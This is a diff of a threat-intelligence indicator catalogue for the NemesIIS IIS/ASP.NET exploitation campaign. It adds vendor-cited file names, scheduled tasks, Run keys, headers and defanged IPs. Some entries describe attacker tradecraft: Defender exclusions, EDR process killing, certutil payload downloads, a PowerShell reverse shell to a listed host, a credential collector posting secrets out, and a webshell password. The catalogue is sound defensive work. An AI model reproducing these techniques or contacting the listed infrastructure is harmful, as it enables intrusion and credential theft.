+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence low; Acronis (remediation advice): standard IIS folder to check, with the web roots, for unexpected `.aspx` files. A standard ASP.NET folder, so generic.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: other; first-hand, confidence low; Huntress (victim telemetry): IIS subfolder where `_vti_<6hex>.aspx` keyed webshells were placed. A standard or common folder name: match only together with the webshell name.
 
 ### `system_web`
@@ -1978,35 +2246,68 @@ type: file_name · ⚠ Do not block
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: tool; first-hand, confidence low; Huntress (victim telemetry): Windows binary seen beneath the loader's `cmd.exe` during discovery (`route print`). Listed in the IOC CSV with no description; a legitimate Windows binary.
 
+### `WDSCLIENTAPI.dll`
+
+type: file_name · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence low; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count): DLL of the `WDSEnum.exe` side-load pair. It shares its name with the Windows Deployment Services client library (our note), so generic.
+
+### `WDSEnum.exe`
+
+type: file_name · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence low; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count): the program of a side-load pair (`WDSEnum.exe` with `WDSCLIENTAPI.dll`) fetched from greedycat[.]oss-cn-hongkong[.]aliyuncs[.]com. Acronis does not say which file is malicious; in a side-load the executable is usually the legitimate one (our reading), so not marked for blocking.
+
 ### `WINMM.dll`
 
 type: file_name · ⚠ Do not block
 
-- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence low; Field Effect (payload retrieval, Variant E): unsigned DLL beside `zoom.exe` in the archive, sharing its name with a Windows system library so the signed program loads it from its own folder. A Windows library name, so generic.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence low; Acronis (sample analysis): name of the WinWatchdog loader; because `winmm.dll` is not on Windows' list of known DLLs, Windows loads the copy in the program's own folder first. A Windows library name, so generic; part of C-10, left untagged.
+- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence low; Field Effect (payload retrieval, Variant E): unsigned DLL beside `zoom.exe` in the archive, sharing its name with a Windows system library so the signed program loads it from its own folder. A Windows library name, so generic. Part of the WinWatchdog activity (C-10), left untagged.
+
+### `WinComponent.lnk`
+
+type: file_name · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence medium; Acronis (endpoint telemetry): shortcut the WinWatchdog installer puts in the common Startup folder (Field Effect gives the full path).
 
 ### `_vti_<6hex>.aspx`
 
 type: file_name · ⚠ pattern, not a literal value
 
-- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: webshell; first-hand, confidence medium; Huntress (victim telemetry, some investigations): small keyed webshells dropped after the attacker checked which IIS folders it could write to, in the subfolders `aspnet_client`, `system_web`, `Config` and `App_Start`. They survive patching and IIS restarts.
+- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: webshell; first-hand, confidence medium; Huntress (victim telemetry, some investigations): small keyed webshells dropped after the attacker checked which IIS folders it could write to, in the subfolders `aspnet_client`, `system_web`, `Config` and `App_Start`. They survive patching and IIS restarts.; VARIANT: `_vti_<any>.aspx` (Acronis; the same naming at a different precision, our reading)
+
+### `_vti_<any>.aspx`
+
+type: file_name · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: webshell; first-hand, confidence medium; Acronis (endpoint telemetry): web shells written to web roots after a probe for write access to every virtual host, some holding the password `nmOps7k2x`. Vendor spelling `_vti_<hex>.aspx` (length not given).; VARIANT: `_vti_<6hex>.aspx` (Huntress; the same naming at a different precision, our reading)
 
 ### `avkiller_2d.zip`
 
-type: file_name
+type: file_name · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence medium; Acronis (endpoint telemetry and sample analysis): the WinWatchdog side-load package. The name matches "AVKiller", Sophos's name for an EDR-killer family, but Acronis says neither the techniques nor the indicators match Sophos's published reporting and treats it as a shared label.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence medium; Field Effect (victim telemetry and payload retrieval, Variant E): archive of `zoom.exe` (signed), `WINMM.dll` (unsigned, side-loaded) and `config_oegzvp.tmp` (apparently an encrypted payload); a tool that "appears designed" to disable security software.
+
+### `b.bat`
+
+type: file_name · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence low; Acronis (endpoint telemetry): batch script of the netsrv operator, active from 15:00 UTC on 2026-12-09 (Acronis: "Not assessed" clustering confidence; objective unconfirmed): it stops competing miners (`xmrig.exe`) and several other processes, copies PowerShell to `C:\ProgramData\pwsh.exe` and hides it, adds a Defender exclusion for `C:\ProgramData\netsvc`, downloads `netsrv.exe` into that folder as `netsvc.exe` with a configuration file, then runs two loops: one restarts `netsvc.exe` every five seconds, the other kills every two seconds any process whose name contains "agent" or "edge". A short generic name (our note); part of C-06, left untagged.; first seen 2026-12-09T15:00Z
 
 ### `config_oegzvp.tmp`
 
-type: file_name
+type: file_name · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis (sample analysis): encrypted second stage in the side-load package, copied to `%APPDATA%` by the loader; Acronis advises removing the `%APPDATA%` copies once the persistence is gone.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Field Effect (payload retrieval, Variant E): third file in `avkiller_2d.zip`; not an executable and "appears to be" an encrypted payload.
 
 ### `conhost.exe`
 
 type: file_name · ⚠ Do not block
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload; first-hand, confidence low; Sophos (customer telemetry; report text): name a Base64-encoded file from 132.243.175[.]158:8008 was decoded to with `certutil` and run, after which the encoded file was deleted (folder not stated). The Windows Console Host's name, so generic; part of the C-07 activity, left untagged.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload; first-hand, confidence low; Sophos (customer telemetry; report text): name a Base64-encoded file from 132.243.175[.]158:8008 was decoded to with `certutil` and run, after which the encoded file was deleted (folder not stated). The Windows Console Host's name, so generic; part of the C-16 activity, left untagged.
 
 ### `defauIt.aspx`
 
@@ -2016,9 +2317,10 @@ type: file_name
 
 ### `finalnimagent.exe`
 
-type: file_name · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: file_name · clusters: [C-16](clusters/C-16-finalnimagent-payload-server.md) (medium)
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos (customer telemetry; report text): file that `certutil` (or `curl`) downloaded from 132.243.175[.]158:8008 and saved as `iis2.exe`; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the C-07 output wrapper). Field Effect relays this (row `Field Effect (via Sophos)`).
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos (customer telemetry; report text): file that `certutil` (or `curl`) downloaded from 132.243.175[.]158:8008 and saved as `iis2.exe`; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the `NEMESIIS-END` output wrapper). Field Effect relays this (row `Field Effect (via Sophos)`).
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis (endpoint telemetry; long tail, not one of its eight clusters; no date or host count): Nim implant from 132.243.175[.]158:8008, saved as `iis2.exe`. Vendor spelling `FinalNimAgent.exe`.
 - [Field Effect (via Sophos)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload; relayed, confidence medium; Field Effect credits Sophos (IOC table; vantage not stated): file `certutil.exe` downloaded and saved as `iis2.exe`.
 
 ### `gp.exe`
@@ -2027,12 +2329,25 @@ type: file_name · ⚠ Do not block
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: tool; first-hand, confidence low; Huntress IOC CSV, no description; the report (victim telemetry, one incident) names `C:\Windows\Temp\gp.exe` as the saved GodPotato binary. A short generic name.
 
+### `h.aspx`
+
+type: file_name · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: webshell; first-hand, confidence low; Acronis (endpoint telemetry): web shell written to a web root. A short generic name (our note).
+
+### `hwa_status.log`
+
+type: file_name · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence high; Acronis (sandbox detonation and victim telemetry): the second status log the WinWatchdog EDR killer writes; the text places both logs in `C:\Windows\Temp`.
+
 ### `iis2.exe`
 
-type: file_name · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: file_name · clusters: [C-16](clusters/C-16-finalnimagent-payload-server.md) (medium)
 
 - [Field Effect (via Sophos)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-09; report date 2026-12-11; roles: payload; relayed, confidence medium; Field Effect relays other vendors (Update 3, without naming them; the IOC table credits Sophos; vantage not stated): name a file fetched with `certutil.exe` was saved as.
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos (customer telemetry; report text): name `finalnimagent.exe` was saved as by `certutil` or `curl`, usually run immediately (folder not stated). Field Effect relays this (row `Field Effect (via Sophos)`).
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis (endpoint telemetry; long tail, not one of its eight clusters; no date or host count): name the Nim implant `FinalNimAgent.exe` was saved as (folder not stated).
 
 ### `iisexpress_worker.exe`
 
@@ -2044,8 +2359,9 @@ type: file_name
 
 type: file_name · ⚠ Do not block
 
-- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: loader; first-hand, confidence low; Huntress (victim telemetry): PowerShell loader retrieved from 45.39.198[.]18. A common file name on its own.; SAME-EVENT?: Field Effect (via researchers) (Field Effect relays unnamed researchers in wording that matches this report; very likely the same incident, not a second one)
-- [Field Effect (via researchers)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: loader; relayed, confidence low; Field Effect relays unnamed researchers (Update 4; vantage not stated) in wording that matches Huntress's report (our reading): a PowerShell loader. A common file name on its own.; SAME-EVENT?: Huntress (Field Effect's relay matches Huntress's report; very likely the same incident, not a second one)
+- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: loader; first-hand, confidence low; Huntress (victim telemetry): PowerShell loader retrieved from 45.39.198[.]18. A common file name on its own. Part of the c05 activity (C-12), left untagged.; SAME-EVENT?: Field Effect (via researchers) (Field Effect relays unnamed researchers in wording that matches this report; very likely the same incident, not a second one)
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence low; Acronis (endpoint telemetry): installer of the c05 operator (Acronis clustering confidence: high). A common file name on its own; part of C-12, left untagged.
+- [Field Effect (via researchers)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: loader; relayed, confidence low; Field Effect relays unnamed researchers (Update 4; vantage not stated) in wording that matches Huntress's report (our reading): a PowerShell loader. A common file name on its own. Part of the c05 activity (C-12), left untagged.; SAME-EVENT?: Huntress (Field Effect's relay matches Huntress's report; very likely the same incident, not a second one)
 
 ### `m15.dll`
 
@@ -2059,11 +2375,18 @@ type: file_name · ⚠ pattern, not a literal value
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: staging_path; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): output file of another variant, with completion marker `NEMESIISEND9F3A`. Vendor spelling `nem_<8 hex characters>.txt`.
 
+### `nemesis_collect.ps1`
+
+type: file_name · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence high; Acronis (endpoint telemetry and script analysis): the nms cloud-credential and machine-key collector (Acronis clustering confidence: medium). Its header calls it a cloud-credential collector for Windows and IIS ported from a "docker-backdoor implant (collect.go, inventory.go)"; it searches cloud and application secrets within a fixed budget (100 seconds, 400 files, 8 MB), compresses and encodes them, and posts them to relays. Acronis: its author "appears" to have adapted a container-focused stealer to IIS within two days of the patch.; first seen 2026-12-10
+
 ### `netsvc.exe`
 
 type: file_name · ⚠ Do not block
 
-- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: miner; first-hand, confidence low; Huntress (victim telemetry, attacker commands in Update #3): Monero-miner executable associated with `C:\ProgramData\netsvc`; attacker commands restarted it if it stopped. A service-like name that other software could use (our note), so generic.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence low; Acronis (endpoint telemetry): the netsrv payload as saved, a 2.4 MB executable that connected to three hosts on port 443; Acronis says the setup "closely resembles" a miner installation but lists the payload as "not identified". A service-like name (our note), so generic; part of C-06, left untagged.
+- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: miner; first-hand, confidence low; Huntress (victim telemetry, attacker commands in Update #3): Monero-miner executable associated with `C:\ProgramData\netsvc`; attacker commands restarted it if it stopped. A service-like name that other software could use (our note), so generic. Part of the netsrv delivery chain (C-06), left untagged.
 
 ### `nm-helper.exe`
 
@@ -2092,6 +2415,18 @@ type: file_name · ⚠ Do not block
 
 - [Unit 42](https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/); first reported 2026-12-13; report date 2026-12-13; roles: persistence; first-hand, confidence low; Unit 42 (honeypot: its unpatched Exchange server, 2026-12-13): file in `Temporary ASP.NET Files` that listed the "YK" miner's persistence DLL (a component Unit 42 names PHOENIX), so the DLL loaded on every application pool start with no service, scheduled task or Run key; the DLL answered NemesIIS-pattern requests lacking the attacker's secret header with an empty HTTP 200. A legitimate ASP.NET file name (our note): look for unexpected DLLs it lists, not for the file.; first seen 2026-12-13
 
+### `qufekocw-<8hex>.<any>`
+
+type: file_name · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium) · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: staging_path; first-hand, confidence high; Acronis (script analysis; IOC table "files received from the operator"): name the infostealer gives files the operator sends, saved in its working folder. Vendor spelling `qufekocw-<8 hex>.<extension>`.
+
+### `rb.ps1`
+
+type: file_name · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence low; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count): PowerShell reverse shell to 129.226.91[.]205:8081. A short generic name (our note).
+
 ### `sh.aspx`
 
 type: file_name · ⚠ Do not block
@@ -2118,15 +2453,23 @@ type: file_name
 
 ### `v8agent.exe`
 
-type: file_name
+type: file_name · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table): the WinWatchdog implant fetched from `/dl/v8agent.exe` and saved as `C:\ProgramData\winsvc.exe`.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): name of the payload on the download host, saved as `C:\ProgramData\winsvc.exe`; Field Effect does not describe it.
+
+### `w<any>.aspx`
+
+type: file_name · ⚠ Do not block · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: webshell; first-hand, confidence low; Acronis (endpoint telemetry): web shells decoded with `certutil` and written to web roots. Vendor spelling `w<hex>.aspx` (length not given). Field Effect's C-08 attempts decode into `C:\inetpub\wwwroot\w<8hex>.aspx`; Acronis does not tie its shells to them (possibly related to C-08, low). The pattern matches any `.aspx` name starting with `w`, so generic (our note).
 
 ### `zoom.exe`
 
 type: file_name · ⚠ Do not block
 
-- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence low; Field Effect (payload retrieval, Variant E): legitimate Zoom executable from `avkiller_2d.zip` used to side-load `WINMM.dll`. Legitimate signed software, so generic.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence low; Acronis (sample analysis): the genuine Zoom-signed binary in the WinWatchdog package, which loads `WINMM.dll` at startup; Acronis says it should not be blocked by hash and the detection is a Zoom binary running from a temporary folder (or `%APPDATA%`) with `WINMM.dll` beside it. Legitimate signed software, so generic; part of C-10, left untagged.
+- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence low; Field Effect (payload retrieval, Variant E): legitimate Zoom executable from `avkiller_2d.zip` used to side-load `WINMM.dll`. Legitimate signed software, so generic. Part of the WinWatchdog activity (C-10), left untagged.
 
 ### `zz_probe.txt`
 
@@ -2150,21 +2493,36 @@ type: scheduled_task · clusters: [C-02](clusters/C-02-etherhiding-python-backdo
 
 ### `WinComponent`
 
-type: scheduled_task
+type: scheduled_task · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "persistence"): one of three tasks the WinWatchdog installer creates, beside a `WinComponent` Run value in HKCU and HKLM and `WinComponent.lnk`; Acronis advises deleting the tasks, Run values and shortcut before the payloads, or `winsvc.exe` returns within five minutes.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: persistence; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): task running `winsvc.exe` at logon (`schtasks /create /tn WinComponent ... /sc onlogon`).
 
 ### `WinUpdate`
 
 type: scheduled_task · ⚠ Do not block
 
-- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: persistence; first-hand, confidence low; Field Effect (victim telemetry, Variant E): task running `winsvc.exe` at startup as SYSTEM with highest privileges; needs administrator rights. A generic name that legitimate software could use (our note).
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence low; Acronis (endpoint telemetry; IOC table "persistence"): task the WinWatchdog installer creates, at startup as SYSTEM. A generic name that legitimate software could use (our note); part of C-10, left untagged.
+- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: persistence; first-hand, confidence low; Field Effect (victim telemetry, Variant E): task running `winsvc.exe` at startup as SYSTEM with highest privileges; needs administrator rights. A generic name that legitimate software could use (our note). Part of the WinWatchdog activity (C-10), left untagged.
 
 ### `WinWatchdog`
 
-type: scheduled_task
+type: scheduled_task · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "persistence"): installer task that runs every five minutes and re-downloads the implant if it has been quarantined, so a server can look clean and reinfect itself minutes later; Acronis names the cluster after it.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: persistence; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): task running `winsvc.exe` every five minutes; Field Effect says it can be created and run under the application pool identity without privilege escalation.
+
+### `ZV7HqjIjz5`
+
+type: scheduled_task · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence high; Acronis (sample analysis; IOC table "persistence"): task the `WINMM.dll` loader registers at logon with highest privileges, pointing to its `%APPDATA%` copy of `zoom.exe`. Acronis says the name is hard-coded in plaintext and "probably" identifies this build rather than the family.
+
+### `ZV7HqjIjz5Svc`
+
+type: scheduled_task · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence high; Acronis (sample analysis; IOC table "persistence"): task the `WINMM.dll` loader registers at startup as SYSTEM; it needs administrator rights, so under a default app pool it "most likely fails" (Acronis). Hard-coded, probably identifying this build rather than the family (Acronis).
 
 ### `\Microsoft\Windows\DeviceHealth\D9ed200e6d1`
 
@@ -2194,7 +2552,7 @@ type: scheduled_task · ⚠ pattern, not a literal value
 
 ### `HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WinComponent`
 
-type: registry_key
+type: registry_key · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: persistence; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): Run value pointing at `C:\ProgramData\winsvc.exe`. Vendor spelling "WinComponent value under HKCU\Software\Microsoft\Windows\CurrentVersion\Run".
 
@@ -2204,10 +2562,11 @@ type: registry_key · ⚠ Do not block
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-09; report date 2026-12-11; roles: target; first-hand, confidence low; Field Effect (victim telemetry; described in Update 3, observed first-hand by Update 6): legitimate key where ASP.NET stores automatically generated machine keys; the machine-key theft command queries it with `reg query ... /s` from the IIS worker. Legitimate on its own.
 - [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: target; first-hand, confidence low; Rapid7 (telemetry from impacted customers): legitimate key where ASP.NET stores auto-generated machine keys; the machine-key collection command queries it with `reg query ... /s`, and Rapid7 says the output held the full `AutoGenKeyV4` key. Legitimate on its own.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence low; Acronis (remediation advice): legitimate key holding ASP.NET's auto-generated machine keys, to be regenerated with the app-pool user's `AutoGenKeyV4` on every server internet-facing and unpatched after 2026-12-08. Legitimate, so generic.
 
 ### `HKLM\Software\Microsoft\Windows\CurrentVersion\Run\WinComponent`
 
-type: registry_key
+type: registry_key · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: persistence; first-hand, confidence medium; Field Effect (victim telemetry, Variant E): Run value pointing at `C:\ProgramData\winsvc.exe`; needs administrator rights. Vendor spelling "WinComponent value under HKLM\Software\Microsoft\Windows\CurrentVersion\Run".
 
@@ -2322,7 +2681,13 @@ type: http_header · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 
 type: http_header
 
-- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: marker; first-hand, confidence medium; Field Effect (IIS logs and endpoint telemetry): response header with a random value that the in-process probe from 23.166.88[.]6 adds so the sender can confirm exploitation; visible only where reverse-proxy or WAF logs record response headers.; first seen 2026-12-09T08:56Z
+- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: marker; first-hand, confidence medium; Field Effect (IIS logs and endpoint telemetry): response header with a random value that the in-process probe from 23.166.88[.]6 adds so the sender can confirm exploitation; visible only where reverse-proxy or WAF logs record response headers.; first seen 2026-12-09T08:56Z; VARIANT: `X-Marker: hackedhacked` (Acronis; a WARP scanner's success marker with a fixed value and HTTP status 888, possibly a different tool, our reading)
+
+### `X-Marker: hackedhacked`
+
+type: http_header · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (partner's IIS logs aligned with endpoint telemetry; one small-business domain controller that also published RD Web Access): a scanner operating through Cloudflare WARP tested about 50 .NET build paths; a successful probe returned HTTP status 888 with this response header, "indicating" the scanner had identified the server as vulnerable. Acronis's hunting list calls HTTP 888 the mark of a third-party scanner. A scanner's marker of unknown intent (our reading), so not marked for blocking.; first seen 2026-12-10T08:42Z; VARIANT: `X-Marker` with a random value (Field Effect, added by an in-process probe from 23.166.88[.]6 on 2026-12-09; the same header name with a different value, possibly a different tool, our reading)
 
 ### `X-Mzlvcq`
 
@@ -2335,6 +2700,12 @@ type: http_header · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
